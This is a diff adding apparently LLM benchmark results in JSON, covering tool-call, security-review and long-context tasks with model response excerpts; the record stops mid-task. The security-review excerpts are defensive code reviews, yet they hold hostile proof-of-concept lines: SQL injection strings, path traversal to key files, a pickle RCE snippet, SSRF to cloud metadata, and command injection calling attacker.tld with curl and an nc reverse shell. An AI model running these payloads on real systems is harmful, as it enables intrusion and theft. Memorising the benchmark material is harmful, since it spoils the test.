+        "valid_fk_insert_succeeds|t",
+        "invalid_fk_insert_rejected|t",
+        "FAIL: check 'warehouses_code_is_unique' returned 'f' (expected 't')",
+        "psql:/home/berdachuk/projects-llm-test/llm-tests/qualbench/fixtures/sql-migrations/05-fk-missing-unique-target/up.candidate.sql:16: NOTICE:  constraint \"fk_shipments_warehouse_code\" of relation \"shipments\" does not exist, skipping"
+      ]
+    },
+    {
+      "category": "mcp-tools",
+      "n_pass": 8,
+      "n_total": 8,
+      "wall_s": 2.9831502437591553,
+      "returncode": 0,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-single-tool-required-args",
+          "passed": true,
+          "elapsed_s": 0.3,
+          "reasons": [],
+          "artifact": {
+            "task_id": "01-single-tool-required-args",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "get_weather"
+            ],
+            "response_excerpt": "Simple call."
+          }
+        },
+        {
+          "id": "02-enum-selection",
+          "passed": true,
+          "elapsed_s": 0.3,
+          "reasons": [],
+          "artifact": {
+            "task_id": "02-enum-selection",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "create_ticket"
+            ],
+            "response_excerpt": "Urgent ticket."
+          }
+        },
+        {
+          "id": "03-numeric-coercion",
+          "passed": true,
+          "elapsed_s": 0.4,
+          "reasons": [],
+          "artifact": {
+            "task_id": "03-numeric-coercion",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "apply_discount"
+            ],
+            "response_excerpt": "Amount 4999 cents, rate 0.15."
+          }
+        },
+        {
+          "id": "04-nested-object-args",
+          "passed": true,
+          "elapsed_s": 0.4,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-nested-object-args",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "create_shipping_label"
+            ],
+            "response_excerpt": "Simple."
+          }
+        },
+        {
+          "id": "05-tool-disambiguation",
+          "passed": true,
+          "elapsed_s": 0.4,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-tool-disambiguation",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "create_calendar_event"
+            ],
+            "response_excerpt": "Create event."
+          }
+        },
+        {
+          "id": "06-missing-info-no-premature-call",
+          "passed": true,
+          "elapsed_s": 0.5,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-missing-info-no-premature-call",
+            "category": "mcp-tools",
+            "finish_reason": "stop",
+            "tool_call_count": 0,
+            "tool_call_names": [],
+            "response_excerpt": "I'd be happy to help send $50 to Jake \u2014 I just need one thing from you:\n\n**Jake's account ID.** I don't have a contacts list or any way to look up \"Jake\" by name, so I can't guess this value.\n\nOnce you provide it, I'll transfer 5000 cents ($50.00) to that account."
+          }
+        },
+        {
+          "id": "07-multi-step-context-carry",
+          "passed": true,
+          "elapsed_s": 0.3,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-multi-step-context-carry",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "issue_refund"
+            ]
+          }
+        },
+        {
+          "id": "08-array-argument",
+          "passed": true,
+          "elapsed_s": 0.3,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-array-argument",
+            "category": "mcp-tools",
+            "finish_reason": "tool_calls",
+            "tool_call_count": 1,
+            "tool_call_names": [
+              "invite_to_meeting"
+            ]
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": []
+    },
+    {
+      "category": "security-review",
+      "n_pass": 8,
+      "n_total": 8,
+      "wall_s": 147.17886400222778,
+      "returncode": 0,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-sql-injection",
+          "passed": true,
+          "elapsed_s": 7.7,
+          "reasons": [],
+          "artifact": {
+            "task_id": "01-sql-injection",
+            "category": "security-review",
+            "response_length": 7800,
+            "response_excerpt": "## Summary\n\nThe single most serious issue is a textbook **SQL injection** (CWE\u201189). Everything else is hardening/defense\u2011in\u2011depth, but several of them matter a lot in practice.\n\n---\n\n## 1. SQL Injection \u2014 CRITICAL\n\n```java\nString query = \"SELECT * FROM users WHERE username = '\" + username + \"'\";\n```\n\nUser-controlled input is concatenated directly into the SQL string. An attacker fully controls the query text.\n\n**Impact:** authentication bypass, arbitrary data exfiltration, data modification/destruction (if the DB account has write rights), and in some configurations (stacked queries, `xp_cmdshell`, `COPY ... PROGRAM`, UDFs) remote code execution.\n\n**Proof of concept:**\n\n```\nusername = ' OR '1'='1' -- \n  \u2192 SELECT * FROM users WHERE username = '' OR '1'='1' -- '\n  \u2192 returns the first row in the users table (often the admin)\n\nusername = admin'-- \n  \u2192 SELECT * FROM users WHERE username = 'admin'--'\n\nusername = x' UNION SELECT id, username, password_hash, credit_card FROM secrets-- \n  \u2192 column data leaked into the returned User object\n\nusername = x'; DROP TABLE users;--   (works if multi-statement is enabled)\n```\n\n**Fix:** use `PreparedStatement` with bind parameters. Never build SQL by concatenation.\n\n```java\nString query = \"SELECT id, username, email FROM users WHERE username = ?\";\ntry (PreparedStatement ps = conn.prepareStatement(query)) {\n    ps.setString(1, username);\n    try (ResultSet rs = ps.executeQuery()) { ... }\n}\n```\n\nBind parameters make the value data, never executable SQL \u2014 the driver handles quoting/encoding correctly.\n\n---\n\n## 2. `SELECT *` \u2014 MEDIUM (data over-exposure / fragile mapping)\n\nSelecting all columns means the query silently pulls in whatever the table contains \u2014 typically `password_hash`, `mfa_secret`, `api_key`, `reset_token`, PII, internal flags. Any of these can leak through logging, ORM mapping, serialization, or an accidental `toString()`. It also breaks the code the moment a column is added/renamed.\n\n**Fix:** enumerate exactly the column... [truncated]"
+          }
+        },
+        {
+          "id": "02-hardcoded-secret",
+          "passed": true,
+          "elapsed_s": 18.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "02-hardcoded-secret",
+            "category": "security-review",
+            "response_length": 12951,
+            "response_excerpt": "# Security Review: `charge_customer`\n\n## Summary\n\n| # | Finding | Severity |\n|---|---------|----------|\n| 1 | Hardcoded API secret in source | **Critical** |\n| 2 | `customer_id` is caller-controlled \u2192 IDOR / charge arbitrary customers | **Critical** |\n| 3 | `amount_cents` is caller-controlled \u2192 attacker sets price | **Critical** |\n| 4 | No idempotency key \u2192 duplicate charges on retry | **High** |\n| 5 | No request timeout \u2192 thread/connection exhaustion | **High** |\n| 6 | No input validation (bool/float/negative/huge amounts, ID format) | **Medium** |\n| 7 | Raw Stripe response returned to caller (PII / card metadata leakage) | **Medium** |\n| 8 | Unhandled exceptions leak internals; `raise_for_status` + `.json()` can raise | **Medium** |\n| 9 | No rate limiting / abuse controls on the charge path | **Medium** |\n| 10 | Full-privilege secret key instead of a restricted key | **Low/Medium** |\n| 11 | Basic auth instead of documented Bearer scheme | **Low** |\n| 12 | No API version pinning | **Low** |\n\n---\n\n## Detailed Findings\n\n### 1. Hardcoded API secret \u2014 Critical\n\n```python\nSTRIPE_API_KEY = \"<REDACTED-FIXTURE-STRIPE-SECRET-KEY-DO-NOT-USE>\"\n```\n\nEven though this instance is a redacted fixture, the *pattern* is the vulnerability. A Stripe **secret key** grants full read/write access to your account: create refunds, read customer PII, create charges, read bank accounts. Once committed, it lives in git history forever \u2014 deleting it in a later commit does not remove it. It also leaks into CI logs, crash reporters, `__pycache__`, and any `repr()` of the module.\n\n**Fix:**\n- Load from the environment or a secret manager (AWS Secrets Manager, GCP Secret Manager, Vault, Doppler). Never from source.\n- **Rotate the key immediately** if a real one was ever committed. Treat it as compromised.\n- Add pre-commit secret scanning (`gitleaks`, `detect-secrets`, `trufflehog`) and GitHub push protection.\n- Use a **restricted key** (see #10) so blast radius is limited.\n\n```python\nimport os\n\ndef... [truncated]"
+          }
+        },
+        {
+          "id": "03-path-traversal",
+          "passed": true,
+          "elapsed_s": 31.3,
+          "reasons": [],
+          "artifact": {
+            "task_id": "03-path-traversal",
+            "category": "security-review",
+            "response_length": 12169,
+            "response_excerpt": "# Security Review: Express File Download Endpoint\n\n## Summary of Findings\n\n| # | Issue | CWE | Severity |\n|---|-------|-----|----------|\n| 1 | Path traversal via unsanitized `req.query.file` | CWE-22 | **Critical** |\n| 2 | No authentication or authorization on the endpoint | CWE-306 / CWE-862 | **Critical** |\n| 3 | Symlinks inside the uploads dir are followed | CWE-59 | **High** |\n| 4 | Unbounded `fs.readFile` into memory (DoS / OOM) | CWE-400 | **High** |\n| 5 | No `Content-Disposition` / `nosniff` / MIME hardening | CWE-16 | **Medium** |\n| 6 | Unvalidated query-param type \u2192 unhandled `TypeError` | CWE-20 | **Low** |\n| 7 | No rate limiting \u2192 filename enumeration | CWE-307 | **Medium** |\n| 8 | Missing security headers (`helmet`) | CWE-693 | **Low** |\n| 9 | No audit logging of downloads | CWE-778 | **Low** |\n| 10 | Deployment/OS-level hardening not addressed | CWE-250 | **Low** |\n\n---\n\n## 1. Path Traversal (Critical)\n\n```js\nconst filePath = path.join(UPLOADS_DIR, filename);\n```\n\n`path.join()` **normalizes** `..` segments \u2014 it does not *contain* them. It happily walks out of the intended directory.\n\n**Proof of concept:**\n\n```\nGET /download?file=../../../../etc/passwd\n\u2192 path.join('/var/app/uploads', '../../../../etc/passwd') === '/etc/passwd'\n\nGET /download?file=../../proc/self/environ        # leaks env vars: DB creds, API keys\nGET /download?file=../../root/.ssh/id_rsa         # private key disclosure\nGET /download?file=../../var/app/config/secrets.json\n```\n\nURL encoding does **not** help you defend \u2014 Express decodes query strings before your handler sees them, so `%2e%2e%2f%2e%2e%2fetc%2fpasswd` arrives as `../../etc/passwd`.\n\nNote that a bare absolute path (`?file=/etc/passwd`) is *not* exploitable here, because `path.join` treats it as a relative segment (`/var/app/uploads/etc/passwd`). The `..` sequence is the actual vector.\n\n**Fix:** Never build a filesystem path from raw user input. Two options, in order of preference:\n\n- **Best:** Accept an opaque identifier (`?... [truncated]"
+          }
+        },
+        {
+          "id": "04-insecure-deserialization",
+          "passed": true,
+          "elapsed_s": 11.5,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-insecure-deserialization",
+            "category": "security-review",
+            "response_length": 10263,
+            "response_excerpt": "# Security Review: `/session/restore`\n\n## Summary\n\n| # | Finding | Severity |\n|---|---------|----------|\n| 1 | Insecure deserialization of untrusted data (`pickle.loads`) \u2192 **Remote Code Execution** | **Critical** |\n| 2 | Unauthenticated endpoint that returns identity data \u2192 authentication bypass / IDOR | High |\n| 3 | No input validation, size limits, or error handling \u2192 DoS / information disclosure | Medium |\n| 4 | Missing CSRF protection, rate limiting, and audit logging | Medium |\n| 5 | Trusting client-supplied identity instead of server-side state | High |\n\n---\n\n## 1. CRITICAL \u2014 Insecure Deserialization \u2192 Remote Code Execution\n\n```python\nsession_obj = pickle.loads(raw)   # raw comes directly from request.form\n```\n\n`pickle` is not a data format, it is an object reconstruction protocol that executes arbitrary Python during unpickling. Any class that defines `__reduce__`, `__reduce_ex__`, or `__setstate__` can run code the moment `loads()` is called. Because `raw` is fully attacker-controlled (base64 is encoding, not encryption or signing), **any anonymous internet client can execute arbitrary code on your server** with the privileges of the Flask process.\n\nA trivial proof of concept:\n\n```python\nimport pickle, base64, os\npayload = base64.b64encode(pickle.dumps(os.system(\"id > /tmp/pwned\"))).decode()\n# POST /session/restore  state=<payload>\n```\n\nReal-world gadget chains (`subprocess`, `os.system`, `pty.spawn`, writing cron/SSH files, reverse shells) make this a full server compromise, not just a crash. This is the classic \"CWE-502: Deserialization of Untrusted Data\" and maps to OWASP A08:2021 (Software and Data Integrity Failures).\n\n### Fix \u2014 do not use `pickle` on any client-supplied bytes\n\n**Option A (best): let the framework manage sessions.** Flask's built-in session is signed with `SECRET_KEY` via `itsdangerous`, so tampering is detected and no code execution is possible.\n\n```python\nfrom flask import session\n\n@app.route('/session/restore', methods=['POST'])\ndef... [truncated]"
+          }
+        },
+        {
+          "id": "05-weak-crypto-hash",
+          "passed": true,
+          "elapsed_s": 16.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-weak-crypto-hash",
+            "category": "security-review",
+            "response_length": 14758,
+            "response_excerpt": "# Security Review: `UserRegistrationService`\n\n**Overall verdict: Not safe to ship.** The core credential-handling logic is fundamentally broken (unsalted MD5), which is a critical, well-known class of vulnerability. Below is a full list, ordered by severity, with fixes.\n\n---\n\n## \ud83d\udd34 CRITICAL\n\n### 1. MD5 used as a password hash\n```java\nMessageDigest md = MessageDigest.getInstance(\"MD5\");\n```\n**Why it's a vulnerability:**\n- MD5 is **cryptographically broken** (collision attacks since 2004\u20132008) and, more importantly for passwords, **designed to be fast**. A single modern GPU computes **tens of billions** of MD5 hashes per second; a single RTX 4090 rig can brute-force most of the MD5 password space in hours.\n- MD5 is a *digest*, not a *key derivation function*. It has no adjustable work factor, so you cannot increase cost as hardware improves.\n- MD5 is disabled/FIPS-restricted in many environments, so this can also fail at runtime in hardened deployments.\n\n**Fix:** Use a memory-hard, adaptive password hashing function. In Spring, inject a `PasswordEncoder`:\n\n```java\n@Bean\npublic PasswordEncoder passwordEncoder() {\n    // Preferred: Argon2id\n    return Argon2PasswordEncoder.defaultsForSpringSecurity_v5_8();\n    // Acceptable fallback: BCryptPasswordEncoder with strength >= 10\n    // Or: PBKDF2PasswordEncoder with >= 310_000 iterations\n}\n```\nBetter still, use `PasswordEncoderFactories.createDelegatingPasswordEncoder()` so hashes are prefixed (`{argon2}`, `{bcrypt}`) and you can upgrade algorithms later without invalidating existing users.\n\n---\n\n### 2. No salt\n```java\nbyte[] hashBytes = md.digest(plainPassword.getBytes());\n```\n**Why it's a vulnerability:**\n- Identical passwords produce **identical hashes**. An attacker who dumps the table instantly learns which users share passwords, and can crack the whole table with one pass.\n- Precomputed **rainbow tables** work directly against unsalted MD5 \u2014 \"5f4dcc3b5aa765d61d8327deb882cf99\" resolves to `password` in any online lookup... [truncated]"
+          }
+        },
+        {
+          "id": "06-ssrf",
+          "passed": true,
+          "elapsed_s": 30.4,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-ssrf",
+            "category": "security-review",
+            "response_length": 12980,
+            "response_excerpt": "# Security Review: `/fetch-preview`\n\n## Summary\n\n| # | Finding | CWE | Severity |\n|---|---------|-----|----------|\n| 1 | Unauthenticated Server-Side Request Forgery (SSRF) | CWE-918 | **Critical** |\n| 2 | Full-read SSRF \u2014 response body echoed to attacker | CWE-918 | **Critical** |\n| 3 | Redirect following bypasses any naive validation | CWE-918 | High |\n| 4 | DNS rebinding / TOCTOU between validation and connect | CWE-367 | High |\n| 5 | Unbounded response body \u2192 memory-exhaustion DoS | CWE-400 | High |\n| 6 | No authN/authZ, no rate limiting \u2192 open proxy / internal scanner | CWE-306 | High |\n| 7 | Unhandled exceptions \u2192 500s, potential info disclosure | CWE-755 | Medium |\n| 8 | Unvalidated content type echoed back \u2192 stored/reflected XSS risk | CWE-79 | Medium |\n| 9 | GET used for a side-effecting operation \u2192 CSRF surface | CWE-650 | Low/Medium |\n| 10 | `trust_env` inherited proxy/CA config | CWE-829 | Low |\n\n---\n\n## 1. Critical: Server-Side Request Forgery\n\n```python\ntarget_url = request.args.get('url')\nresp = requests.get(target_url, timeout=5)\n```\n\nThe user fully controls the destination, and the **server** makes the request from inside your network perimeter. Anything the server can reach, the attacker can reach \u2014 and because you return `resp.text`, they can *read* the responses.\n\n**Concrete attacks:**\n\n```\n# Cloud instance credentials \u2192 full account takeover\nGET /fetch-preview?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/\nGET /fetch-preview?url=http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\n\n# Internal admin surfaces, never exposed to the internet\nGET /fetch-preview?url=http://127.0.0.1:5000/console        # Werkzeug debugger \u2192 RCE\nGET /fetch-preview?url=http://10.0.0.5:9200/_search?q=*     # Elasticsearch\nGET /fetch-preview?url=http://192.168.1.1/admin/            # router / printer UI\nGET /fetch-preview?url=http://localhost:11211/stats         # memcached\n```\n\n**Fix:** never fetch an arbitrary ... [truncated]"
+          }
+        },
+        {
+          "id": "07-broken-access-control",
+          "passed": true,
+          "elapsed_s": 10.8,
+          "reasons": [],
+          "artifact": {
+            "task_id": "07-broken-access-control",
+            "category": "security-review",
+            "response_length": 8831,
+            "response_excerpt": "## Summary\n\nThe single most serious problem is that **authentication is being treated as authorization**. The endpoint proves *who* is calling but never checks *whether they're allowed to see this particular invoice*. That's OWASP API1:2023 (Broken Object Level Authorization) \u2014 the #1 API risk, and the one that shows up most in real breach reports.\n\nBelow is everything I found, ordered by severity.\n\n---\n\n## 1. Broken Object Level Authorization (BOLA / IDOR) \u2014 **Critical**\n\n```java\nInvoice invoice = invoiceRepository.findById(invoiceId)...\nreturn ResponseEntity.ok(invoice);\n```\n\n`findById` filters by **primary key only**. There is no predicate tying the row to the caller. Any authenticated user can read any invoice in the system by changing one number in the URL:\n\n```\nGET /api/invoices/1041   \u2192 user A's invoice\nGET /api/invoices/1042   \u2192 user B's invoice\n```\n\nThis is a full read-side compromise of the invoice dataset. It also can't be fixed by hiding the UI \u2014 the endpoint is directly reachable.\n\n**Fix:** scope the query to the authenticated principal (or an explicit policy check), and push it into the data layer so it can't be forgotten.\n\n```java\n// Repository: make the owner part of the lookup signature\npublic interface InvoiceRepository extends JpaRepository<Invoice, UUID> {\n    Optional<Invoice> findByIdAndOwnerId(UUID id, UUID ownerId);\n}\n```\n\n```java\n@GetMapping(\"/{invoiceId}\")\npublic ResponseEntity<InvoiceDto> getInvoice(@PathVariable UUID invoiceId,\n                                             @AuthenticationPrincipal UserPrincipal me) {\n    return invoiceService.findForViewer(invoiceId, me)   // throws / returns 404\n            .map(ResponseEntity::ok)\n            .orElseThrow(() -> new ResponseStatusException(HttpStatus.NOT_FOUND));\n}\n```\n\n```java\n@Service\n@RequiredArgsConstructor\npublic class InvoiceService {\n\n    private final InvoiceRepository invoices;\n    private final AuditLogger audit;\n\n    public Optional<InvoiceDto> findForViewer(UUID invoiceId, Use... [truncated]"
+          }
+        },
+        {
+          "id": "08-command-injection",
+          "passed": true,
+          "elapsed_s": 20.2,
+          "reasons": [],
+          "artifact": {
+            "task_id": "08-command-injection",
+            "category": "security-review",
+            "response_length": 13818,
+            "response_excerpt": "# Security Review: `/convert` Document Conversion Endpoint\n\n## Summary\n\n| # | Finding | Severity |\n|---|---------|----------|\n| 1 | OS command injection via `filename` (`shell=True` + f-string) | **Critical** |\n| 2 | Path traversal / arbitrary file read (input path + `send_file`) | **High** |\n| 3 | Argument injection (leading `-` in filename) | **High** |\n| 4 | Untrusted-input RCE surface: unsandboxed LibreOffice | **High** |\n| 5 | Predictable shared `/tmp` paths \u2192 symlink/race/collision attacks | **Medium-High** |\n| 6 | No authentication, authorization, or rate limiting | **Medium-High** |\n| 7 | No size/count limits \u2192 resource exhaustion DoS | **Medium** |\n| 8 | No timeout on subprocess \u2192 hanging-process DoS | **Medium** |\n| 9 | Unhandled `CalledProcessError` \u2192 500 + information disclosure | **Low-Medium** |\n| 10 | Output filename mismatch / no validation of conversion result | **Low** |\n| 11 | Missing security headers, caching, and audit logging | **Low** |\n\n---\n\n## 1. OS Command Injection \u2014 **Critical**\n\n```python\ncmd = f\"libreoffice --headless --convert-to pdf --outdir /tmp/converted /tmp/uploads/{filename}\"\nsubprocess.run(cmd, shell=True, check=True)\n```\n\n`filename` comes directly from user input and is interpolated into a string executed by `/bin/sh`. Any shell metacharacter breaks out of the intended command.\n\n**Proof of concept:**\n\n```\nfilename=x; curl http://attacker.tld/$(cat /etc/passwd | base64 -w0);.docx\nfilename=x$(nc -e /bin/sh attacker.tld 4444).docx\nfilename=x`id > /tmp/pwned`.docx\n```\n\nThis yields **full remote code execution** as the service user. If the app runs as root (common in containers), it's total compromise.\n\n**Fix:** Never use `shell=True` with dynamic input. Pass an argument list, and validate the filename against an allowlist before use.\n\n```python\nsubprocess.run(\n    [\"libreoffice\", \"--headless\", \"--convert-to\", \"pdf\",\n     \"--outdir\", str(outdir), str(input_path)],\n    shell=False, check=True, timeout=60,\n)\n```\n\nNote that removing `s... [truncated]"
+          }
+        }
+      ],
+      "artifact_count": 8,
+      "logs": []
+    },
+    {
+      "category": "long-context",
+      "n_pass": 10,
+      "n_total": 10,
+      "wall_s": 140.61501812934875,
+      "returncode": 0,
+      "timed_out": false,
+      "tasks": [
+        {
+          "id": "01-8k-pos10",
+          "passed": true,
+          "elapsed_s": 3.7,
+          "reasons": [],
+          "artifact": {
+            "task_id": "01-8k-pos10",
+            "category": "long-context",
+            "expected_marker": "XK-1001-ALFA-9273-NEEDLE",
+            "target_tokens": 8000,
+            "position_pct": 0.1,
+            "response_length": 1962,
+            "response_excerpt": "XK-1001-ALFA-9273-NEEDLE\n\nThe codebase is essentially eleven distinct modules duplicated across 38 versioned files (job_scheduler, inventory, payment_webhook, search_index, notification, saga, cache, rate_limiter, audit_log, feature_flags, event_bus, agent_tool_router), so every defect below repeats ~3\u20134 times and should be fixed once in a shared library rather than per-shard. Notable correctness/thread-safety issues: `InventoryService._get_lock` has a check-then-create race that can hand two threads different locks for the same SKU (and `_locks` grows unboundedly); `EventBus.publish` reads `_subscribers` and appends to `_dead_letter` without holding `self.lock`; `AuditLog.record/flush` mutate `_buffer` with no lock at all and never clear it after flushing (so entries are re-written and the buffer grows forever); `PaymentWebhookHandler._seen_recently` is an unbounded, never-expiring, unsynchronized dict whose dedupe key ignores `event_id`, so legitimate repeat payments for the same order/amount are silently dropped while the ledger/order-service calls are non-atomic and non-idempotent. Performance and completeness gaps: `SearchIndexWriter.search` is an O(corpus) full scan that re-lowercases every document per query with no inverted index, and `_version` is incremented non-atomically; `RegionalScheduler` accepts jobs but never assigns them (no dequeue, no worker load balancing, `capacity_per_worker`/`last_seen` unused, FIFO ignores `priority`); `SagaOrchestrator` only records instances and never executes steps or compensations; `RateLimiter` leaks a deque per client key forever; `CacheLayer` holds a single global lock and never evicts expired entries proactively; `AgentToolRouter.register_tool` is unsynchronized and `call` re-reads `_handlers` outside the lock; `FeatureFlags` uses MD5 (fine for bucketing but flagged by scanners) and `rollout_pct` is unvalidated; `NotificationDispatcher` has a `_retry_queue` that is never drained.",
+            "first_line": "XK-1001-ALFA-9273-NEEDLE"
+          }
+        },
+        {
+          "id": "02-8k-pos50",
+          "passed": true,
+          "elapsed_s": 5.5,
+          "reasons": [],
+          "artifact": {
+            "task_id": "02-8k-pos50",
+            "category": "long-context",
+            "expected_marker": "XK-1002-BRAVO-4418-NEEDLE",
+            "target_tokens": 8000,
+            "position_pct": 0.5,
+            "response_length": 3808,
+            "response_excerpt": "XK-1002-BRAVO-4418-NEEDLE\n\n**Review summary (brief, as requested):**\n\nThe codebase is largely copy-paste duplication \u2014 11 distinct components each repeated 3\u20134 times with only the version suffix changed (e.g. `job_scheduler_v0/v12/v24/v36`, `inventory_service_v1/v13/v25/v37`), which means every bug below exists in 3\u20134 places and any fix must be applied to all copies (or better, the modules should be collapsed into one shared implementation).\n\nMost notable defects:\n\n- **`inventory_service`**: `_get_lock()` mutates `self._locks` without holding a lock, so two threads can create separate locks for the same SKU key and both enter the critical section \u2014 a classic oversell race. Also `reserve()` accepts negative/zero `quantity` (negative quantity *increases* availability), never updates `updated_at`, and there is no `release`/`commit` counterpart, so reservations leak forever.\n- **`payment_webhook_handler`**: dedupe key ignores `event_id` and uses provider+order+amount, so two legitimately distinct payments for the same order/amount are silently dropped; `_seen_recently` is never pruned (unbounded memory growth despite the name \"recently\"), is not thread-safe, and the ledger write + `mark_paid` are non-atomic with no rollback if the second call fails.\n- **`event_bus`**: `publish()` reads `_subscribers` and appends to `_dead_letter` without holding `self.lock`, defeating the lock used in `subscribe()`; handlers run synchronously so one slow/blocking subscriber stalls all publishers, and there is no unsubscribe or wildcard support.\n- **`audit_log`**: `flush()` serializes the buffer but never clears it, so every subsequent flush rewrites all prior entries (O(n\u00b2) growth); no lock, no size cap, no error handling around `sink.write`, and audit data is lost on crash since it's only in memory.\n- **`rate_limiter`**: `defaultdict(deque)` grows unboundedly per `client_key` with no eviction; `time.time()` is wall-clock and can jump backwards under NTP adjustment; single global lock i... [truncated]",
+            "first_line": "XK-1002-BRAVO-4418-NEEDLE"
+          }
+        },
+        {
+          "id": "03-8k-pos90",
+          "passed": true,
+          "elapsed_s": 3.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "03-8k-pos90",
+            "category": "long-context",
+            "expected_marker": "XK-1003-CHARLIE-8801-NEEDLE",
+            "target_tokens": 8000,
+            "position_pct": 0.9,
+            "response_length": 2175,
+            "response_excerpt": "XK-1003-CHARLIE-8801-NEEDLE\n\nThe codebase is essentially eleven distinct modules duplicated three times each with only version-suffixed names, so every defect below applies identically across all copies. The most serious issues are: `InventoryService._get_lock` mutating `_locks` without a guard (two threads can create separate locks for the same SKU key, allowing overselling), and `reserve` never validating `quantity > 0` or persisting `updated_at`; `PaymentWebhookHandler._seen_recently` growing unboundedly, never expiring, and deduplicating on provider/order/amount rather than `event_id` (so legitimate repeat charges are dropped while true replays with different amounts pass), plus non-atomic ledger/order updates with no rollback; `AuditLog.record`/`flush` being unsynchronized and never clearing `_buffer` after a flush (duplicate writes, unbounded memory, lost entries on crash); `EventBus.publish` reading `_subscribers` and appending to `_dead_letter` outside the lock while handlers run synchronously in the publisher's thread (a slow or re-subscribing handler blocks or corrupts iteration); `AgentToolRouter.register_tool` writing `_handlers`/`_in_flight` without the lock, and `call` re-reading `_handlers[name]` outside the lock so a concurrent re-registration can raise `KeyError`; `SagaOrchestrator` storing steps/compensations but never executing or compensating anything, with `instances` unbounded and unsynchronized; `RegionalScheduler` accepting jobs into a plain list with no assignment, priority ordering, worker heartbeat refresh, or capacity enforcement; `SearchIndexWriter` doing an O(n) full scan with substring matching (no tokenization, so \"cat\" matches \"concatenate\"), no locking, and a `_version` that ignores deletes; `RateLimiter` leaking a `deque` per client key forever and using wall-clock time (jumps under NTP adjustment); `CacheLayer` holding a single global lock for all keys and never evicting expired entries proactively; `NotificationDispatcher` retryi... [truncated]",
+            "first_line": "XK-1003-CHARLIE-8801-NEEDLE"
+          }
+        },
+        {
+          "id": "04-64k-pos10",
+          "passed": true,
+          "elapsed_s": 12.9,
+          "reasons": [],
+          "artifact": {
+            "task_id": "04-64k-pos10",
+            "category": "long-context",
+            "expected_marker": "XK-2001-DELTA-5567-NEEDLE",
+            "target_tokens": 64000,
+            "position_pct": 0.1,
+            "response_length": 1485,
+            "response_excerpt": "XK-2001-DELTA-5567-NEEDLE\n\nThe 311 files are really only ~11 distinct modules copy-pasted with incremented version suffixes, so every defect below is replicated dozens of times rather than being isolated. The most serious recurring issues: `InventoryService._get_lock` has a check-then-create race on `_locks` (two threads can get different locks for the same SKU, allowing overselling), and `reserve` never validates `quantity > 0` or updates `updated_at`; `PaymentWebhookHandler` dedupes on `provider:order_id:amount` instead of `event_id` (so legitimate repeat charges are silently dropped) while `_seen_recently` grows forever and is never cleaned or locked, and the ledger/order-service calls aren't atomic so a failure after `record_payment` leaves the event marked seen and the order unpaid. Also notable: `AuditLog.flush()` never clears `_buffer` (duplicate writes and unbounded growth), `EventBus.publish` reads `_subscribers` and appends to `_dead_letter` without the lock, `RateLimiter` keeps a deque per client key indefinitely (memory leak / unbounded keys), `SearchIndexWriter.search` is an O(n) full scan with no locking and `_version` isn't atomic, `SagaOrchestrator` stores steps/compensations but never executes or compensates anything, `AgentToolRouter.register_tool` mutates shared dicts outside the lock, and `RegionalScheduler` accepts jobs and registers workers but has no assignment logic at all \u2014 `capacity_per_worker`, `priority`, and `current_load` are dead.",
+            "first_line": "XK-2001-DELTA-5567-NEEDLE"
+          }
+        },
+        {
+          "id": "05-64k-pos50",
+          "passed": true,
+          "elapsed_s": 12.5,
+          "reasons": [],
+          "artifact": {
+            "task_id": "05-64k-pos50",
+            "category": "long-context",
+            "expected_marker": "XK-2002-ECHO-3392-NEEDLE",
+            "target_tokens": 64000,
+            "position_pct": 0.5,
+            "response_length": 1247,
+            "response_excerpt": "XK-2002-ECHO-3392-NEEDLE\n\nThe codebase is essentially the same eleven modules copy-pasted ~300 times with incremented version suffixes, so every defect is replicated hundreds of times rather than being isolated. The most serious recurring issues are: `InventoryService._get_lock()` mutating `self._locks` outside any lock (two threads can create separate locks for the same SKU, allowing overselling); `EventBus.publish()` reading `_subscribers` and appending to `_dead_letter` without holding `self.lock`; `AuditLog.flush()` never clearing `_buffer` after writing, so it re-serializes and re-writes the entire history on every flush; and the payment webhook dedupe keying on provider/order/amount instead of `event_id` (so legitimate repeat charges are dropped) while `_seen_recently` grows unboundedly and is never checked for expiry. Also notable: `SearchIndexWriter` does a full O(n) scan with per-query string rebuilding, `RateLimiter`'s `defaultdict(deque)` leaks a key per client forever, `SagaOrchestrator` stores steps/compensations but never executes or compensates anything, `AgentToolRouter.register_tool` isn't lock-protected and can reset in-flight counters, and `NotificationDispatcher`'s retry queue is populated but never drained.",
+            "first_line": "XK-2002-ECHO-3392-NEEDLE"
+          }
+        },
+        {
+          "id": "06-64k-pos90",
+          "passed": true,
+          "elapsed_s": 10.0,
+          "reasons": [],
+          "artifact": {
+            "task_id": "06-64k-pos90",
+            "category": "long-context",
+            "expected_marker": "XK-2003-FOXTROT-7714-NEEDLE",
+            "target_tokens": 64000,
+            "position_pct": 0.9,
+            "response_length": 1293,
